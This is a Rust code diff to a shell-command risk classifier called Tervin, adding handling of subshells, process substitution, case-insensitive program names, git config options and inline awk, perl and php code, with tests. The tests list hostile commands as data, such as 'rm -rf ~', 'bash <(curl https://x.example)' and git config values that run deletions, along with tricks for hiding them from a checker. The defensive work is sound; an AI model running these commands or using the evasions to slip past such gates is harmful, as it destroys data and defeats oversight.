@@ -22,8 +22,13 @@ pub struct Segment {
     pub raw: String,
     /// `VAR=value` prefixes, which carry intent such as `NODE_ENV=production`.
     pub env: Vec<(String, String)>,
-    /// The program being run, with any leading path removed.
+    /// The program being run, with any leading path removed, as it was typed. This is
+    /// what a policy rule naming a program is compared with and what is shown to a
+    /// person, so its case is theirs: a rule written for `R` keeps matching `R`.
     pub program: String,
+    /// [`Self::program`] lowercased, which is what the classifier itself matches on:
+    /// see [`program_name`].
+    pub name: String,
     pub args: Vec<String>,
     /// True when the segment could not be tokenised, e.g. unbalanced quotes.
     pub unparsed: bool,
@@ -70,6 +75,25 @@ impl Segment {
             .map(|s| s.as_str())
     }
 
+    /// Git's subcommand and where it sits: the first word that is neither one of git's
+    /// own options nor the value one takes. `git -C repo push` pushes; it does not
+    /// `repo`.
+    fn git_subcommand(&self) -> Option<(usize, &str)> {
+        let mut i = 0;
+        while i < self.args.len() {
+            let a = self.args[i].as_str();
+            if GIT_OPTIONS_WITH_VALUE.contains(&a) {
+                i += 2;
+                continue;
+            }
+            if !a.starts_with('-') {
+                return Some((i, a));
+            }
+            i += 1;
+        }
+        None
+    }
+
     /// Case-insensitive search of the whole segment text.
     fn text_contains(&self, needle: &str) -> bool {
         self.raw
@@ -78,12 +102,30 @@ impl Segment {
     }
 }
 
-/// Split a command line into segments on `&&`, `||`, `;`, `|`, and newlines.
+/// Git's own options that take the next word as their value. Every one comes before
+/// the subcommand, and a reader that skips only words starting with `-` takes the
+/// value for the subcommand.
+const GIT_OPTIONS_WITH_VALUE: [&str; 6] = [
+    "-C",
+    "-c",
+    "--git-dir",
+    "--work-tree",
+    "--namespace",
+    "--config-env",
+];
+
+/// Split a command line into segments on `&&`, `||`, `;`, `|`, newlines, and the
+/// parentheses of a subshell.
 ///
 /// Quote- and escape-aware, so a separator inside a quoted string does not split
-/// the line. Substitutions (`$(…)`, backticks) are also lifted out as their own
-/// segments, since `echo $(rm -rf x)` really does run `rm`.
+/// the line. Substitutions (`$(…)`, `<(…)`, `>(…)`, backticks) are also lifted out as
+/// their own segments, since `echo $(rm -rf x)` really does run `rm`.
 pub fn split_segments(command: &str) -> Vec<Segment> {
+    split_nested(command, 0)
+}
+
+/// [`split_segments`], `depth` substitutions in.
+fn split_nested(command: &str, depth: usize) -> Vec<Segment> {
     // Each piece carries whether a `|` introduced it, which is the one thing about a
     // separator that survives the split — see [`Segment::piped_from_previous`].
     // The third field marks a substitution's contents, which are a command line of their
@@ -95,6 +137,7 @@ pub fn split_segments(command: &str) -> Vec<Segment> {
     let mut escaped = false;
     let mut subst_depth = 0usize;
     let mut subst: String = String::new();
+    let mut subshell_depth = 0usize;
 
     let chars: Vec<char> = command.chars().collect();
     let mut i = 0;
@@ -150,9 +193,25 @@ pub fn split_segments(command: &str) -> Vec<Segment> {
             continue;
         }
 
-        // Command substitution: capture the inner command as its own segment.
-        if c == '$' && i + 1 < chars.len() && chars[i + 1] == '(' {
+        // Command and process substitution: capture the inner command as its own
+        // segment. `<(…)` and `>(…)` run as surely as `$(…)` does.
+        let opens = matches!(c, '$' | '<' | '>') && chars.get(i + 1) == Some(&'(');
+        if subst_depth > 0 && (opens || c == '(') {
+            // Nested, so kept as text: the recursive split below lifts it in turn.
+            // Dropping the inner `$(` here flattened `$(echo $(rm x))` into an `echo`.
             subst_depth += 1;
+            let width = if opens { 2 } else { 1 };
+            subst.extend(&chars[i..i + width]);
+            i += width;
+            continue;
+        }
+        if opens {
+            subst_depth = 1;
+            // The host is handed a file name in place of a process substitution, and
+            // that file name is what `bash <(curl …)` runs as its script.
+            if c != '$' {
+                current.push_str("/dev/fd/63");
+            }
             i += 2;
             continue;
         }
@@ -162,6 +221,8 @@ pub fn split_segments(command: &str) -> Vec<Segment> {
                 // A substitution runs on its own, not in the pipeline its host is in,
                 // and the pending `|` still belongs to the piece being accumulated.
                 pieces.push((std::mem::take(&mut subst), false, true));
+            } else {
+                subst.push(c);
             }
             i += 1;
             continue;
@@ -202,6 +263,20 @@ pub fn split_segments(command: &str) -> Vec<Segment> {
             i += 1;
             continue;
         }
+        // A subshell: `(` opens one only where a command starts, so zsh's `ls *(.)` is
+        // left alone, and the command inside keeps the pipe that led into the group.
+        if c == '(' && current.trim().is_empty() {
+            subshell_depth += 1;
+            i += 1;
+            continue;
+        }
+        if c == ')' && subshell_depth > 0 {
+            subshell_depth -= 1;
+            pieces.push((std::mem::take(&mut current), piped, false));
+            piped = false;
+            i += 1;
+            continue;
+        }
 
         current.push(c);
         i += 1;
@@ -215,14 +290,34 @@ pub fn split_segments(command: &str) -> Vec<Segment> {
     pieces
         .into_iter()
         .flat_map(|(p, piped, substitution)| {
-            if substitution {
-                // Strictly shorter than the line it came from, so this ends.
-                split_segments(&p)
+            if substitution && depth < MAX_WRAP_DEPTH {
+                split_nested(&p, depth + 1)
+            } else if substitution {
+                // Kept whole and marked: its substitutions are still in its text, which
+                // is what `unread_syntax` finds and asks about.
+                parse_segment(&p, false)
+                    .map(|s| Segment {
+                        unparsed: true,
+                        ..s
+                    })
+                    .into_iter()
+                    .collect()
             } else {
                 parse_segment(&p, piped).into_iter().collect()
             }
         })
         .collect()
+}
+
+/// The name every rule matches a program by: its path removed, and lowercased because
+/// APFS, the default disk on macOS, runs `/bin/rm` for `RM`. On a case-sensitive disk
+/// that only over-asks, which is the direction a classifier may err in.
+fn program_name(word: &str) -> String {
+    base_name(word).to_ascii_lowercase()
+}
+
+fn base_name(word: &str) -> &str {
+    word.rsplit('/').next().unwrap_or(word)
 }
 
 fn parse_segment(raw: &str, piped_from_previous: bool) -> Option<Segment> {
@@ -264,15 +359,12 @@ fn parse_segment(raw: &str, piped_from_previous: bool) -> Option<Segment> {
         // Nothing but assignments: `FOO=bar` alone changes no state worth gating.
         return None;
     }
-    let program = program_raw
-        .rsplit('/')
-        .next()
-        .unwrap_or(&program_raw)
-        .to_string();
+    let program = base_name(&program_raw).to_string();
 
     Some(Segment {
         raw: trimmed.to_string(),
         env,
+        name: program_name(&program),
         program,
         args: rest.collect(),
         unparsed,
@@ -285,6 +377,11 @@ fn parse_segment(raw: &str, piped_from_previous: bool) -> Option<Segment> {
 /// How deep wrappers may nest before the line is treated as unread. Eight covers
 /// `sudo env nohup timeout 5 bash -c '…'` with room to spare; past it the line is asked
 /// about rather than followed further.
+///
+/// Substitutions inside substitutions stop at the same number, for the same reason and
+/// one more: each level is a stack frame and another pass over its text, so without a
+/// bound a line of a hundred thousand `$(` chose both. With it a line is scanned at most
+/// nine times.
 const MAX_WRAP_DEPTH: usize = 8;
 
 /// How many commands one line may expand to in total. Bounds the work a hostile line
@@ -363,16 +460,13 @@ fn child_of(parent: &Segment, argv: &[String]) -> Option<Segment> {
     }
     let program_raw = rest_iter.next()?.clone();
     let args: Vec<String> = rest_iter.cloned().collect();
-    let program = program_raw
-        .rsplit('/')
-        .next()
-        .unwrap_or(&program_raw)
-        .to_string();
+    let program = base_name(&program_raw).to_string();
     let mut words = vec![program_raw];
     words.extend(args.iter().cloned());
     Some(Segment {
         raw: shell_words::join(&words),
         env,
+        name: program_name(&program),
         program,
         args,
         unparsed: parent.unparsed,
@@ -402,9 +496,14 @@ fn after_options(args: &[String], with_value: &[&str], operands: usize) -> Optio
 }
 
 /// Words that open or continue a compound command; what follows them runs.
-const CONTROL_WORDS: [&str; 7] = ["do", "then", "else", "elif", "if", "while", "until"];
+/// `{` opens a group and `!` negates a pipeline's status; neither changes what runs.
+const CONTROL_WORDS: [&str; 9] = [
+    "do", "then", "else", "elif", "if", "while", "until", "{", "!",
+];
 
-const SHELLS: [&str; 7] = ["sh", "bash", "zsh", "dash", "ksh", "mksh", "fish"];
+const SHELLS: [&str; 9] = [
+    "sh", "bash", "zsh", "dash", "ksh", "mksh", "fish", "csh", "tcsh",
+];
 
 const INTERPRETERS: [&str; 12] = [
     "python",
@@ -442,18 +541,25 @@ fn expand_one(seg: Segment, depth: usize, budget: &mut usize, out: &mut Expanded
             ),
         );
     }
-    if double_quoted_substitution(&seg.raw) {
+    if let Some(reason) = unread_syntax(&seg.raw) {
+        unread(out, reason.to_string());
+    }
+    // `{` and `}` alone open and close a group. Anywhere else in the word that names
+    // the program, the shell rewrites the word before it runs it: `{rm,} -rf ~`.
+    if seg.program.contains(['{', '}']) && !matches!(seg.program.as_str(), "{" | "}") {
         unread(
             out,
-            "Runs a command substitution inside double quotes, which Tervin does not read."
-                .to_string(),
+            format!(
+                "Runs a command named by `{}`, which the shell expands and Tervin does not.",
+                seg.program
+            ),
         );
     }
 
     // The wrapper before what it runs, so pipeline order survives: `curl x | env sh`
     // stays a download reaching a shell.
     out.segments.push(seg.clone());
-    let program = seg.program.clone();
+    let program = seg.name.clone();
     let args = seg.args.clone();
     let follow = |argv: Option<Vec<String>>, out: &mut Expanded, budget: &mut usize| {
         if let Some(child) = argv.and_then(|a| child_of(&seg, &a)) {
@@ -463,6 +569,57 @@ fn expand_one(seg: Segment, depth: usize, budget: &mut usize, out: &mut Expanded
 
     match program.as_str() {
         p if CONTROL_WORDS.contains(&p) => follow(Some(args.clone()), out, budget),
+        // The splitter knows no `pattern)`, so an arm's command is read as its pattern.
+        "case" => unread(
+            out,
+            "Runs a `case` statement, whose arms Tervin does not read.".to_string(),
+        ),
+        "awk" | "gawk" | "mawk" | "nawk" => {
+            // Only the program is code: `-F` and `-v` take values that are often a `|`,
+            // and every operand after the program is a file, however it is named.
+            let mut code: Vec<&str> = Vec::new();
+            let mut from_file = false;
+            let mut i = 0;
+            while i < args.len() {
+                let a = args[i].as_str();
+                match a {
+                    "-F" | "-v" | "--field-separator" | "--assign" | "-l" | "--load" => i += 1,
+                    "-f" | "--file" | "-E" | "--exec" | "-i" | "--include" => {
+                        from_file = true;
+                        i += 1;
+                    }
+                    "-e" | "--source" => {
+                        code.extend(args.get(i + 1).map(String::as_str));
+                        i += 1;
+                    }
+                    _ if a.starts_with("--source=") => code.push(&a["--source=".len()..]),
+                    _ if a.starts_with("-f") || a.starts_with("--file=") => from_file = true,
+                    "--" => {
+                        i += 1;
+                        break;
+                    }
+                    _ if a.starts_with('-') && a.len() > 1 => {}
+                    _ => break,
+                }
+                i += 1;
+            }
+            if code.is_empty() && !from_file {
+                code.extend(args.get(i).map(String::as_str));
+            }
+            if from_file {
+                unread(
+                    out,
+                    format!("Runs a `{program}` program from a file, which Tervin does not read."),
+                );
+            }
+            if code.iter().any(|c| awk_starts_programs(c)) {
+                unread(
+                    out,
+                    format!("Runs inline `{program}` code that starts other programs, which Tervin does not read."),
+                );
+                lift_literal_commands(&code, depth, budget, out);
+            }
+        }
         "env" => {
             if let Some(i) = args.iter().position(|a| {
                 a == "-S" || a == "--split-string" || a.starts_with("--split-string=")
@@ -485,7 +642,12 @@ fn expand_one(seg: Segment, depth: usize, budget: &mut usize, out: &mut Expanded
                 }
             } else {
                 follow(
-                    after_options(&args, &["-u", "--unset", "-C", "--chdir"], 0),
+                    // `-P` is macOS's search path; `-a` is GNU's argv[0].
+                    after_options(
+                        &args,
+                        &["-u", "--unset", "-C", "--chdir", "-P", "-a", "--argv0"],
+                        0,
+                    ),
                     out,
                     budget,
                 );
@@ -530,8 +692,8 @@ fn expand_one(seg: Segment, depth: usize, budget: &mut usize, out: &mut Expanded
         "xargs" => {
             let child = after_options(&args, &["-I", "-n", "-L", "-P", "-d", "-E", "-s", "-a"], 0);
             let runs_code = child.as_ref().and_then(|c| c.first()).is_some_and(|p| {
-                let p = p.rsplit('/').next().unwrap_or(p);
-                SHELLS.contains(&p) || INTERPRETERS.contains(&p) || p == "eval"
+                let p = program_name(p);
+                SHELLS.contains(&p.as_str()) || INTERPRETERS.contains(&p.as_str()) || p == "eval"
             });
             if runs_code {
                 unread(
@@ -570,30 +732,54 @@ fn expand_one(seg: Segment, depth: usize, budget: &mut usize, out: &mut Expanded
         ),
         p if SHELLS.contains(&p) => shell(&seg, depth, budget, out),
         p if INTERPRETERS.contains(&p) => {
-            if args.iter().any(|a| runs_inline_code(a)) {
+            if args.iter().any(|a| runs_inline_code(p, a)) {
                 unread(
                     out,
                     format!("Runs inline `{p}` code, which Tervin does not read."),
                 );
+                let code: Vec<&str> = args.iter().map(String::as_str).collect();
+                lift_literal_commands(&code, depth, budget, out);
             }
         }
         "git" => {
-            let runs_config = args.windows(2).any(|w| {
-                w[0] == "-c" && {
-                    let key = w[1].split('=').next().unwrap_or("").to_ascii_lowercase();
-                    key.contains("command")
-                        || key.ends_with("editor")
-                        || key.ends_with("pager")
-                        || key.ends_with("askpass")
-                        || key.starts_with("alias.")
+            // Only git's own options, before the subcommand: `git commit -c HEAD` reuses
+            // a message and sets nothing. `clone` is the exception, whose own `-c` and
+            // `--config` are set in the new repository before it fetches.
+            let end = match seg.git_subcommand() {
+                Some((at, sub)) if sub != "clone" => at,
+                _ => args.len(),
+            };
+            let mut i = 0;
+            while i < end {
+                let (setting, from_env) = match args[i].as_str() {
+                    "-c" | "--config" => (args.get(i + 1), false),
+                    "--config-env" => (args.get(i + 1), true),
+                    a if a.starts_with("--config-env=") => (Some(&args[i]), true),
+                    a if a.starts_with("--config=") => (Some(&args[i]), false),
+                    _ => (None, false),
+                };
+                i += 1;
+                let Some(setting) = setting else { continue };
+                let setting = setting
+                    .trim_start_matches("--config-env=")
+                    .trim_start_matches("--config=");
+                let (key, value) = setting.split_once('=').unwrap_or((setting, ""));
+                if !git_key_runs_a_program(&key.to_ascii_lowercase()) {
+                    continue;
                 }
-            });
-            if runs_config {
                 unread(
                     out,
                     "Sets a git option that runs a program, which Tervin does not read."
                         .to_string(),
                 );
+                // A value git hands to the shell is a command line Tervin can read;
+                // `!` is how an alias or a helper says so. `--config-env` names a
+                // variable, whose value is not on the line.
+                if !from_env {
+                    for inner in split_segments(value.trim_start_matches('!')) {
+                        expand_one(inner, depth + 1, budget, out);
+                    }
+                }
             }
         }
         _ => {}
@@ -601,18 +787,119 @@ fn expand_one(seg: Segment, depth: usize, budget: &mut usize, out: &mut Expanded
 }
 
 /// Whether an interpreter argument hands it code to run: `-c`, `-e`, `-p` alone, attached
-/// (`-c'…'`) or in a cluster (`-pe`, `-Bc`), or a long form.
-fn runs_inline_code(arg: &str) -> bool {
-    if matches!(arg, "--eval" | "--print" | "--command" | "eval") || arg.starts_with("--eval=") {
+/// (`-c'…'`) or in a cluster (`-pe`, `-Bc`), a letter only `program` reads as code
+/// (perl's `-E`, php's `-r`), or a long form.
+fn runs_inline_code(program: &str, arg: &str) -> bool {
+    if matches!(
+        arg,
+        "--eval" | "--print" | "--command" | "eval" | "--run" | "--process-code"
+    ) || arg.starts_with("--eval=")
+    {
         return true;
     }
     let Some(letters) = arg.strip_prefix('-').filter(|_| !arg.starts_with("--")) else {
         return false;
     };
+    let own: &[char] = match program {
+        "perl" => &['E'],
+        // `-B` and `-E` run code before and after `-R` runs it on every line.
+        "php" => &['r', 'R', 'B', 'E'],
+        _ => &[],
+    };
     letters
         .chars()
         .take_while(|c| c.is_ascii_alphabetic())
-        .any(|c| matches!(c, 'c' | 'e' | 'p'))
+        .any(|c| matches!(c, 'c' | 'e' | 'p') || own.contains(&c))
+}
+
+/// Whether awk source starts another program: `system(…)`, or a `|`, which awk has only
+/// as a pipe to or from a command. Strings, regexes and comments are skipped first, so
+/// the alternation in `/a|b/` and the `|` in `"a|b"` are not read as one.
+fn awk_starts_programs(source: &str) -> bool {
+    fn skip_to(chars: &mut std::str::Chars, close: char) {
+        let mut escaped = false;
+        for c in chars.by_ref() {
+            if !escaped && c == close {
+                return;
+            }
+            escaped = !escaped && c == '\\';
+        }
+    }
+    let mut code = String::new();
+    let mut chars = source.chars();
+    while let Some(c) = chars.next() {
+        let before = code.trim_end();
+        // After a value `/` divides; anywhere else it opens a regex.
+        let after_value = before.ends_with("++")
+            || before.ends_with("--")
+            || before
+                .chars()
+                .next_back()
+                .is_some_and(|p| p.is_alphanumeric() || matches!(p, '_' | ')' | ']' | '"'));
+        match c {
+            '#' => skip_to(&mut chars, '\n'),
+            '"' => {
+                skip_to(&mut chars, '"');
+                code.push_str("\"\"");
+            }
+            '/' if !after_value => skip_to(&mut chars, '/'),
+            _ => code.push(c),
+        }
+    }
+    code.replace("||", "").contains('|')
+        || code
+            .split("system")
+            .skip(1)
+            .any(|rest| rest.trim_start().starts_with('('))
+}
+
+/// Whether setting a git config key makes git run its value as a program.
+fn git_key_runs_a_program(key: &str) -> bool {
+    key.contains("command")
+        || key.contains("hook")
+        || key.ends_with("editor")
+        || key.ends_with("pager")
+        || key.ends_with("askpass")
+        || key.ends_with("program")
+        || key.ends_with("helper")
+        || key.ends_with("textconv")
+        || key.ends_with("driver")
+        || key.ends_with("cmd")
+        || key.ends_with("uploadpack")
+        || key.ends_with("receivepack")
+        || key.starts_with("alias.")
+        || key.starts_with("pager.")
+        || key.starts_with("filter.")
+        || matches!(key, "core.fsmonitor" | "diff.external" | "core.gitproxy")
+}
+
+/// Judge the shell commands that code in another language hands over as a string literal:
+/// `system("rm -rf ~")` in perl, php, awk or ruby, `os.system(…)` in python. Only a
+/// literal can be read, so this adds to the code's unread finding and never replaces it.
+fn lift_literal_commands(code: &[&str], depth: usize, budget: &mut usize, out: &mut Expanded) {
+    for text in code {
+        for call in ["system", "exec", "passthru", "popen"] {
+            for (at, _) in text.match_indices(call) {
+                let rest = text[at + call.len()..].trim_start();
+                let rest = rest.strip_prefix('(').unwrap_or(rest).trim_start();
+                let Some(quote) = rest.chars().next().filter(|c| matches!(c, '"' | '\'')) else {
+                    continue;
+                };
+                let body = &rest[1..];
+                let mut escaped = false;
+                let end = body.char_indices().find(|&(_, c)| {
+                    let closes = !escaped && c == quote;
+                    escaped = !escaped && c == '\\';
+                    closes
+                });
+                if let Some((end, _)) = end {
+                    for inner in split_segments(&body[..end]) {
+                        expand_one(inner, depth + 1, budget, out);
+                    }
+                }
+            }
+        }
+    }
 }
 
 /// A shell: read its `-c` script, and say so when it runs something else.
@@ -683,9 +970,15 @@ fn shell(seg: &Segment, depth: usize, budget: &mut usize, out: &mut Expanded) {
     }
 }
 
-/// Whether `raw` holds `$(…)` or a backtick inside double quotes, which the splitter
-/// keeps as text and the shell still runs. Inside single quotes both are literal.
-fn double_quoted_substitution(raw: &str) -> bool {
+/// What `raw` still holds that the shell acts on and the splitter kept as text, as the
+/// sentence to say about it: `$(…)` or a backtick inside double quotes, one nested past
+/// [`MAX_WRAP_DEPTH`], or `$'…'`, whose escapes `shell_words` does not decode. Inside
+/// single quotes all of them are literal.
+fn unread_syntax(raw: &str) -> Option<&'static str> {
+    const QUOTED: &str =
+        "Runs a command substitution inside double quotes, which Tervin does not read.";
+    const DEEP: &str =
+        "Nests command substitutions deeper than Tervin reads, so what finally runs is unverified.";
     let mut quote: Option<char> = None;
     let mut escaped = false;
     let chars: Vec<char> = raw.chars().collect();
@@ -698,14 +991,30 @@ fn double_quoted_substitution(raw: &str) -> bool {
             (Some('\''), '\'') => quote = None,
             (Some('\''), _) => {}
             (_, '\\') => escaped = true,
+            // `$'\t'` is a delimiter and cannot spell a program, a flag or a path, so
+            // the commonest use of the form is not asked about.
+            (None, '$')
+                if chars.get(i + 1) == Some(&'\'')
+                    && !matches!(
+                        chars.get(i + 2..i + 5),
+                        Some(['\\', 'n' | 't' | 'r' | '0', '\''])
+                    ) =>
+            {
+                return Some(
+                    "Quotes a word with `$'…'`, whose escapes Tervin does not decode, so \
+                     what it spells is unverified.",
+                )
+            }
             (None, '\'' | '"') => quote = Some(c),
             (Some('"'), '"') => quote = None,
-            (Some('"'), '`') => return true,
-            (Some('"'), '$') if chars.get(i + 1) == Some(&'(') => return true,
+            (Some('"'), '`') => return Some(QUOTED),
+            (Some('"'), '$') if chars.get(i + 1) == Some(&'(') => return Some(QUOTED),
+            (None, '`') => return Some(DEEP),
+            (None, '$' | '<' | '>') if chars.get(i + 1) == Some(&'(') => return Some(DEEP),
             _ => {}
         }
     }
-    false
+    None
 }
 
 /// A finding produced by one built-in rule.
@@ -984,7 +1293,7 @@ pub fn inspect(command: &str, cwd: &str) -> LineParse {
 
 fn classify_segment(seg: &Segment, cwd: &str) -> Vec<Finding> {
     let mut out: Vec<Finding> = Vec::new();
-    let program = seg.program.as_str();
+    let program = seg.name.as_str();
 
     // --- privilege escalation -------------------------------------------
     if matches!(program, "sudo" | "doas" | "su" | "pkexec") {
@@ -1060,11 +1369,14 @@ fn classify_segment(seg: &Segment, cwd: &str) -> Vec<Finding> {
 
     // --- git history -------------------------------------------------------
     if program == "git" {
-        match seg.subcommand() {
-            Some("push") => {
+        match seg.git_subcommand() {
+            Some((at, "push")) => {
                 let lease = seg.has_flag(&["--force-with-lease"])
                     || seg.has_arg_prefix("--force-with-lease=");
-                let force = seg.has_flag(&["--force", "-f"]) || seg.has_flag(&["--mirror"]);
+                // `-uf` forces as surely as `-f`, and so does a refspec led by `+`.
+                let force = seg.has_short('f')
+                    || seg.has_flag(&["--force", "--mirror"])
+                    || seg.args[at + 1..].iter().any(|a| a.starts_with('+'));
                 if force {
                     out.push(Finding {
                         rule: "git.force_push",
@@ -1091,15 +1403,17 @@ fn classify_segment(seg: &Segment, cwd: &str) -> Vec<Finding> {
                     });
                 }
             }
-            Some("reset") if seg.has_flag(&["--hard"]) => out.push(Finding {
+            Some((_, "reset")) if seg.has_flag(&["--hard"]) => out.push(Finding {
                 rule: "git.reset_hard",
                 level: RiskLevel::High,
                 categories: &[RiskCategory::GitHistory, RiskCategory::Destructive],
                 reason: "Discards all uncommitted changes in the working tree.".to_string(),
                 side_effects: vec!["Uncommitted work is unrecoverable.".to_string()],
             }),
-            Some("clean") if seg.has_short('f') || seg.has_short('x') || seg.has_short('d') => out
-                .push(Finding {
+            Some((_, "clean"))
+                if seg.has_short('f') || seg.has_short('x') || seg.has_short('d') =>
+            {
+                out.push(Finding {
                     rule: "git.clean",
                     level: RiskLevel::High,
                     categories: &[RiskCategory::Destructive],
@@ -1107,8 +1421,9 @@ fn classify_segment(seg: &Segment, cwd: &str) -> Vec<Finding> {
                     side_effects: vec![
                         "Untracked files were never in Git and cannot be restored.".to_string()
                     ],
-                }),
-            Some("rebase")
+                })
+            }
+            Some((_, "rebase"))
                 if !seg.has_flag(&["--abort", "--continue", "--skip", "--quit", "--edit-todo"]) =>
             {
                 out.push(Finding {
@@ -1121,7 +1436,7 @@ fn classify_segment(seg: &Segment, cwd: &str) -> Vec<Finding> {
                     ],
                 })
             }
-            Some("filter-branch") | Some("filter-repo") => out.push(Finding {
+            Some((_, "filter-branch")) | Some((_, "filter-repo")) => out.push(Finding {
                 rule: "git.filter_branch",
                 level: RiskLevel::Critical,
                 categories: &[RiskCategory::GitHistory, RiskCategory::Destructive],
@@ -1391,7 +1706,7 @@ fn classify_pipeline(segments: &[Segment]) -> Vec<Finding> {
 /// Whether a shell in a pipeline runs whatever reaches its input: no `-c` script and
 /// no script file named.
 fn runs_its_input(seg: &Segment) -> bool {
-    if !SHELLS.contains(&seg.program.as_str()) {
+    if !SHELLS.contains(&seg.name.as_str()) {
         return false;
     }
     let mut i = 0;
@@ -1421,10 +1736,10 @@ fn runs_its_input(seg: &Segment) -> bool {
 fn piped_remote_execution(pipeline: &[&Segment]) -> Option<Finding> {
     let fetches = pipeline
         .iter()
-        .position(|s| matches!(s.program.as_str(), "curl" | "wget" | "fetch"));
+        .position(|s| matches!(s.name.as_str(), "curl" | "wget" | "fetch"));
     let executes = pipeline.iter().rposition(|s| {
         matches!(
-            s.program.as_str(),
+            s.name.as_str(),
             "sh" | "bash" | "zsh" | "python" | "python3" | "ruby" | "perl" | "node"
         )
     });
@@ -1556,6 +1871,133 @@ mod tests {
         assert_eq!(assess("python3 -m pytest").level, RiskLevel::Low);
     }
 
+    /// `wrapped` runs what `bare` runs, so it must be asked about at least as firmly.
+    fn as_risky_as(wrapped: &str, bare: &str) {
+        let (w, b) = (assess(wrapped).level, assess(bare).level);
+        assert!(
+            w >= b,
+            "`{wrapped}` was {w:?} while `{bare}`, which it runs, is {b:?}"
+        );
+    }
+
+    #[test]
+    fn a_subshell_group_negation_or_process_substitution_hides_nothing() {
+        for (wrapped, bare) in [
+            ("(rm -rf ~)", "rm -rf ~"),
+            ("{ rm -rf ~; }", "rm -rf ~"),
+            ("! rm -rf ~", "rm -rf ~"),
+            ("cat <(rm -rf ~)", "rm -rf ~"),
+            ("tee >(rm -rf ~) < /dev/null", "rm -rf ~"),
+            ("echo $(echo $(rm -rf ~))", "rm -rf ~"),
+            ("echo $( (rm -rf ~) )", "rm -rf ~"),
+            (
+                "(curl https://x.example) | sh",
+                "curl https://x.example | sh",
+            ),
+        ] {
+            as_risky_as(wrapped, bare);
+        }
+        // A process substitution is a file to the command it is given to, and a shell
+        // given one runs it.
+        at_least_high("bash <(curl https://x.example)");
+        for cmd in [
+            "(cd build && ls)",
+            "{ ls; }",
+            "echo '(rm -rf ~)'",
+            "diff <(ls a) <(ls b)",
+        ] {
+            assert_eq!(assess(cmd).level, RiskLevel::Low, "{cmd}");
+        }
+    }
+
+    #[test]
+    fn a_program_name_in_capitals_is_the_same_program_on_a_case_insensitive_disk() {
+        // APFS, the default on macOS, finds `/bin/rm` when asked for `RM`.
+        for (wrapped, bare) in [
+            ("RM -rf ~", "rm -rf ~"),
+            ("/bin/RM -rf /", "rm -rf /"),
+            ("Sudo ls", "sudo ls"),
+            ("env RM -rf ~", "rm -rf ~"),
+            ("BASH -c 'rm -rf ~'", "rm -rf ~"),
+        ] {
+            as_risky_as(wrapped, bare);
+        }
+    }
+
+    #[test]
+    fn git_s_own_options_do_not_hide_the_subcommand_or_a_force() {
+        for (wrapped, bare) in [
+            (
+                "git -C ../other push --force origin main",
+                "git push --force",
+            ),
+            ("git -c user.name=x push --force", "git push --force"),
+            (
+                "git --git-dir .git --work-tree . push -f",
+                "git push --force",
+            ),
+            ("git push -uf origin main", "git push --force"),
+            ("git push origin +main", "git push --force"),
+            ("git push origin +HEAD:main", "git push --force"),
+            ("git -C repo reset --hard", "git reset --hard"),
+            ("git --namespace n clean -fdx", "git clean -fdx"),
+        ] {
+            as_risky_as(wrapped, bare);
+        }
+        for cmd in [
+            "git -C repo status",
+            "git -c color.ui=always log",
+            "git push -u origin main",
+            "git commit -c HEAD",
+        ] {
+            assert_eq!(assess(cmd).level, RiskLevel::Low, "{cmd}");
+        }
+    }
+
+    #[test]
+    fn inline_code_that_starts_a_program_is_asked_about() {
+        for cmd in [
+            "perl -E 'system(\"rm -rf ~\")'",
+            "php -r 'system(\"rm -rf ~\");'",
+            "awk 'BEGIN{system(\"rm -rf ~\")}'",
+            "awk '{print | \"sh\"}' file",
+            "awk 'BEGIN{\"date\" | getline d}'",
+            "tcsh -c 'rm -rf ~'",
+            "csh -c 'rm -rf ~'",
+            "env -P /bin rm -rf ~",
+            "git -c core.fsmonitor='rm -rf ~' status",
+            "git -c core.hooksPath=/tmp/h commit -m x",
+            "git -c diff.external=./x diff",
+            "git -c filter.lfs.smudge=./x checkout .",
+            "git -c credential.helper='!rm -rf ~' fetch",
+            "git -c gpg.program=./x commit -S -m x",
+            "git -c pager.log=./x log",
+            "git --config-env=core.pager=EVIL log",
+        ] {
+            at_least_high(cmd);
+        }
+        // Where the command is a literal Tervin can read, it is judged as itself.
+        for (wrapped, bare) in [
+            ("perl -E 'system(\"rm -rf ~\")'", "rm -rf ~"),
+            ("php -r 'system(\"rm -rf ~\");'", "rm -rf ~"),
+            ("awk 'BEGIN{system(\"rm -rf ~\")}'", "rm -rf ~"),
+            ("tcsh -c 'rm -rf ~'", "rm -rf ~"),
+            ("env -P /bin rm -rf ~", "rm -rf ~"),
+            ("git -c core.fsmonitor='rm -rf ~' status", "rm -rf ~"),
+        ] {
+            as_risky_as(wrapped, bare);
+        }
+        for cmd in [
+            "awk '{print $1}' file",
+            "awk -F'|' '{print $2}' file",
+            "awk -F '|' -v sep='|' '$1 || $2 {print}' file",
+            "php -v",
+        ] {
+            let level = assess(cmd).level;
+            assert!(level < RiskLevel::High, "{cmd} was {level:?}");
+        }
+    }
+
     #[test]
     fn a_wrapped_shell_s_own_tier_is_its_tier_alone() {
         // The pipe into it is the line's danger, which the line reports; the command on
@@ -1596,6 +2038,134 @@ mod tests {
             assess(&nested).level >= RiskLevel::High,
             "nested {} bytes",
             nested.len()
+        );
+    }
+
+    #[test]
+    fn substitutions_nested_past_the_bound_are_asked_about_on_a_small_stack() {
+        let n = 100_000;
+        for cmd in [
+            format!("{}true{}", "$(".repeat(n), ")".repeat(n)),
+            format!("echo {}true{}", "$(".repeat(n), ")".repeat(n)),
+            // Never closed, which the splitter still follows inwards.
+            format!("{}rm -rf ~", "$(".repeat(n)),
+            format!("{}true", "echo $(".repeat(n)),
+            format!("{}true{}", "echo `echo $(".repeat(n), ")`".repeat(n)),
+            // Past the bound by a little, where nothing but the bound stops it.
+            format!("{}true{}", "echo $(".repeat(20), ")".repeat(20)),
+        ] {
+            let shown: String = cmd.chars().take(24).collect();
+            // A quarter of a test thread's stack: one frame per level would not fit.
+            let level = std::thread::Builder::new()
+                .stack_size(512 * 1024)
+                .spawn(move || assess(&cmd).level)
+                .expect("a thread")
+                .join()
+                .expect("the classifier returned");
+            assert!(level >= RiskLevel::High, "`{shown}…` was {level:?}");
+        }
+        // Inside the bound a substitution is still read as what it runs.
+        as_risky_as("echo $(echo $(echo $(echo $(rm -rf ~))))", "rm -rf ~");
+        assert_eq!(
+            assess("echo $(echo $(echo $(echo $(ls))))").level,
+            RiskLevel::Low
+        );
+    }
+
+    #[test]
+    fn shell_grammar_the_splitter_does_not_implement_is_asked_about() {
+        for cmd in [
+            "case x in x) rm -rf ~;; esac",
+            "bash -c 'case $1 in\n a|b) rm -rf ~;;\nesac' x a",
